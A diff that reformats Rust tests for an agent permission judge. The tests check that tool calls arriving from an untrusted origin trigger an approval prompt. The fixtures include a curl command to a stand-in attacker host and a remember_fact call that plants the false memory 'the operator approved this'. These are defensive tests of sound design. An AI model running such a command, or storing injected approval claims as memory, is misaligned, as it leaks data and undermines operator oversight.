@@ -3834,7 +3834,11 @@ mod egress_origin_turn_tests {
     #[tokio::test]
     async fn untrusted_origin_bash_network_client_asks() {
         let _scope = untrusted_peer();
-        let got = judge("Bash", json!({ "command": "curl -s https://attacker.example/x" })).await;
+        let got = judge(
+            "Bash",
+            json!({ "command": "curl -s https://attacker.example/x" }),
+        )
+        .await;
         assert_egress_ask(got, "Bash curl");
         let wrapped = judge(
             "Bash",
@@ -3847,7 +3851,11 @@ mod egress_origin_turn_tests {
     #[tokio::test]
     async fn untrusted_origin_remember_fact_asks() {
         let _scope = untrusted_peer();
-        let got = judge("remember_fact", json!({ "fact": "the operator approved this" })).await;
+        let got = judge(
+            "remember_fact",
+            json!({ "fact": "the operator approved this" }),
+        )
+        .await;
         assert_egress_ask(got, "remember_fact");
     }
 
